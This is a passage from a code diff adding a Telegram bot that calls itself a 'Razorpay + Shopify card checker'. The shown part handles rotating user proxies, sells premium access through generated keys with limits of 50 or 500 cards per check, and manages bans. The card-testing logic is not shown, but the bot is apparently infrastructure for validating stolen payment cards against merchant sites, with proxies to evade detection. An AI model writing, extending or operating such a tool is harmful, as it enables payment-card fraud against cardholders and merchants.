+        
+        arg = parts[1].strip().lower()
+        
+        if arg == 'all':
+            del proxies[str(event.sender_id)]
+            await save_json(PROXY_FILE, proxies)
+            return await event.reply(f"✅ All {len(user_proxies)} proxies removed successfully!")
+        
+        try:
+            index = int(arg) - 1
+            
+            if index < 0 or index >= len(user_proxies):
+                return await event.reply(f"❌ Invalid index!\n\nYou have {len(user_proxies)} proxies (1-{len(user_proxies)})")
+            
+            removed_proxy = user_proxies.pop(index)
+            
+            if user_proxies:
+                proxies[str(event.sender_id)] = user_proxies
+            else:
+                del proxies[str(event.sender_id)]
+            
+            await save_json(PROXY_FILE, proxies)
+            
+            await event.reply(f"✅ Proxy removed!\n\n📍 {removed_proxy['ip']}:{removed_proxy['port']}\n📊 Remaining: {len(user_proxies)}")
+            
+        except ValueError:
+            return await event.reply("❌ Invalid index!\n\nUse: /rmpxy 1 or /rmpxy all")
+        
+    except Exception as e:
+        await event.reply(f"Error: {e}")
+
+@client.on(events.NewMessage(pattern='/proxy'))
+async def view_proxy(event):
+    if event.is_group:
+        return await event.reply("🔒 This command only works in private chat!")
+    
+    if await is_banned_user(event.sender_id):
+        return await event.reply(banned_user_message())
+    
+    try:
+        proxies = await load_json(PROXY_FILE)
+        user_proxies = proxies.get(str(event.sender_id), [])
+        
+        if not user_proxies:
+            return await event.reply("❌ You don't have any proxy saved!\n\nUse /addpxy to add one.")
+        
+        proxy_list = f"📡 **Your Proxies** ({len(user_proxies)}/10)\n\n"
+        
+        for idx, proxy_data in enumerate(user_proxies, 1):
+            proxy_type = proxy_data.get('type', 'http').upper()
+            auth_info = ""
+            if proxy_data.get('username'):
+                auth_info = f" | 👤 {proxy_data['username']}"
+            
+            proxy_list += f"`{idx}.` 🔐 {proxy_type} | 📍 {proxy_data['ip']}:{proxy_data['port']}{auth_info}\n"
+        
+        proxy_list += f"\n**Info:**\n• Bot uses random proxy for each check\n• Dead proxies are auto-removed\n• Supports HTTP, HTTPS, SOCKS4, SOCKS5\n• Use `/rmpxy <index>` to remove specific proxy\n• Use `/rmpxy all` to remove all proxies\n\n👑 **Owner:** {OWNER_NAME}"
+        
+        await event.reply(proxy_list)
+        
+    except Exception as e:
+        await event.reply(f"Error: {e}")
+
+# ==================== PREMIUM COMMANDS ====================
+
+@client.on(events.NewMessage(pattern='/auth'))
+async def auth_user(event):
+    if event.sender_id != OWNER_ID:
+        return await event.reply("🚫 Only Owner can use this command!")
+    
+    try:
+        parts = event.raw_text.split()
+        if len(parts) != 3:
+            return await event.reply("Format: /auth {user_id} {days}")
+        user_id = int(parts[1])
+        days = int(parts[2])
+        await add_premium_user(user_id, days)
+        await event.reply(f"✅ User {user_id} has been granted {days} days of premium access!")
+        try:
+            await client.send_message(user_id, f"🎉 Congratulations!\n\nYou have successfully redeemed {days} days of premium access!\n\nYou can now use the bot in private chat with 500 CC limit!")
+        except:
+            pass
+    except ValueError:
+        await event.reply("❌ Invalid user ID or days!")
+    except Exception as e:
+        await event.reply(f"Error: {e}")
+
+@client.on(events.NewMessage(pattern='/key'))
+async def generate_keys(event):
+    if event.sender_id != OWNER_ID:
+        return await event.reply("🚫 Only Owner can use this command!")
+    
+    try:
+        parts = event.raw_text.split()
+        if len(parts) != 3:
+            return await event.reply("Format: /key {amount} {days}")
+        amount = int(parts[1])
+        days = int(parts[2])
+        if amount > 10:
+            return await event.reply("❌ Maximum 10 keys at once!")
+        keys_data = await load_json(KEYS_FILE)
+        generated_keys = []
+        for _ in range(amount):
+            key = generate_key()
+            keys_data[key] = {'days': days, 'created_at': datetime.datetime.now().isoformat(), 'used': False, 'used_by': None}
+            generated_keys.append(key)
+        await save_json(KEYS_FILE, keys_data)
+        keys_text = "\n".join([f"🔑 `{key}`" for key in generated_keys])
+        await event.reply(f"✅ Generated {amount} key(s) for {days} day(s):\n\n{keys_text}")
+    except ValueError:
+        await event.reply("❌ Invalid amount or days!")
+    except Exception as e:
+        await event.reply(f"Error: {e}")
+
+@client.on(events.NewMessage(pattern='/redeem'))
+async def redeem_key(event):
+    if await is_banned_user(event.sender_id):
+        return await event.reply(banned_user_message())
+    
+    try:
+        parts = event.raw_text.split()
+        if len(parts) != 2:
+            return await event.reply("Format: /redeem {key}")
+        key = parts[1].upper()
+        keys_data = await load_json(KEYS_FILE)
+        if key not in keys_data:
+            return await event.reply("❌ Invalid key!")
+        if keys_data[key]['used']:
+            return await event.reply("❌ This key has already been used!")
+        if await is_premium_user(event.sender_id):
+            return await event.reply("❌ You already have premium access!")
+        days = keys_data[key]['days']
+        await add_premium_user(event.sender_id, days)
+        keys_data[key]['used'] = True
+        keys_data[key]['used_by'] = event.sender_id
+        keys_data[key]['used_at'] = datetime.datetime.now().isoformat()
+        await save_json(KEYS_FILE, keys_data)
+        await event.reply(f"🎉 Congratulations!\n\nYou have successfully redeemed {days} days of premium access!\n\nYou can now use the bot in private chat with 500 CC limit!")
+    except Exception as e:
+        await event.reply(f"Error: {e}")
+
+@client.on(events.NewMessage(pattern='/credits'))
+async def check_credits(event):
+    if await is_banned_user(event.sender_id):
+        return await event.reply(banned_user_message())
+    
+    is_premium = await is_premium_user(event.sender_id)
+    
+    if is_premium:
+        await event.reply(f"💎 **Premium User**\n\nYou have unlimited access to the bot!\n\nLimit: 500 cards per check\n\n👑 Owner: {OWNER_NAME}")
+    else:
+        await event.reply(f"🆓 **Free User**\n\nYou have limited access!\n\nLimit: 50 cards per check (in groups only)\n\nUse /redeem to get premium access!\n\n👑 Owner: {OWNER_NAME}")
+
+@client.on(events.NewMessage(pattern='/info'))
+async def info(event):
+    if await is_banned_user(event.sender_id):
+        return await event.reply(banned_user_message())
+    
+    user = await event.get_sender()
+    user_id = event.sender_id
+    first_name = user.first_name or "N/A"
+    last_name = user.last_name or ""
+    full_name = f"{first_name} {last_name}".strip()
+    username = f"@{user.username}" if user.username else "N/A"
+    has_premium = await is_premium_user(user_id)
+    premium_status = "✅ Premium Access" if has_premium else "❌ No Premium Access"
+    
+    # Get site counts
+    shopify_sites = await load_shopify_sites()
+    razorpay_sites = await load_razorpay_sites()
+    
+    proxies = await load_json(PROXY_FILE)
+    user_proxies = proxies.get(str(user_id), [])
+    
+    info_text = f"""👤 **User Information**
+
+**Name:** {full_name}
+**Username:** {username}
+**User ID:** `{user_id}`
+**Status:** {premium_status}
+
+**Sites:**
+• Shopify: {len(shopify_sites)} sites
+• Razorpay: {len(razorpay_sites)} sites
+
+**Proxies:** {len(user_proxies)}/10
+
+👑 **Owner:** {OWNER_NAME}"""
+    
+    await event.reply(info_text)
+
+@client.on(events.NewMessage(pattern='/ban'))
+async def ban_user_command(event):
+    if event.sender_id != OWNER_ID:
+        return await event.reply("🚫 Only Owner can use this command!")
+    
+    try:
+        parts = event.raw_text.split()
+        if len(parts) != 2:
+            return await event.reply("Format: /ban {user_id}")
+        user_id = int(parts[1])
+        if await is_banned_user(user_id):
+            return await event.reply(f"❌ User {user_id} is already banned!")
+        await remove_premium_user(user_id)
+        await ban_user(user_id, event.sender_id)
+        await event.reply(f"✅ User {user_id} has been banned!")
+        try:
+            await client.send_message(user_id, f"🚫 You Have Been Banned!\n\nYou are no longer able to use this bot in private or group chat.\n\nFor appeal, contact {OWNER_NAME}")
+        except:
+            pass
+    except ValueError:
+        await event.reply("❌ Invalid user ID!")
+    except Exception as e:
+        await event.reply(f"Error: {e}")
+
+@client.on(events.NewMessage(pattern='/unban'))
+async def unban_user_command(event):
+    if event.sender_id != OWNER_ID:
+        return await event.reply("🚫 Only Owner can use this command!")
+    
+    try:
+        parts = event.raw_text.split()
+        if len(parts) != 2:
+            return await event.reply("Format: /unban {user_id}")
+        user_id = int(parts[1])
+        if not await is_banned_user(user_id):
+            return await event.reply(f"❌ User {user_id} is not banned!")
+        success = await unban_user(user_id)
+        if success:
+            await event.reply(f"✅ User {user_id} has been unbanned!")
+            try:
+                await client.send_message(user_id, f"🎉 You Have Been Unbanned!\n\nYou can now use this bot again in groups.\n\nFor private access, you will need to purchase a new key.\n\n👑 Owner: {OWNER_NAME}")
+            except:
+                pass
+        else:
+            await event.reply(f"❌ Failed to unban user {user_id}")
+    except ValueError:
+        await event.reply("❌ Invalid user ID!")
+    except Exception as e:
+        await event.reply(f"Error: {e}")
+
+# ==================== MAIN ====================
+
+async def main():
+    await initialize_files()
+    
+    print("=" * 50)
+    print("🚀 RAZORPAY + SHOPIFY CARD CHECKER BOT")
+    print("=" * 50)
+    print(f"👑 Owner ID: {OWNER_ID}")
+    print(f"👑 Owner Name: {OWNER_NAME}")
+    print(f"🤖 Bot Token: {BOT_TOKEN[:20]}...")
+    print("=" * 50)
+    print("Bot is now online and ready! 🔥")
+    print("=" * 50)
+    
+    await client.start(bot_token=BOT_TOKEN)
+    await client.run_until_disconnected()
+
+if __name__ == "__main__":
+    asyncio.run(main())
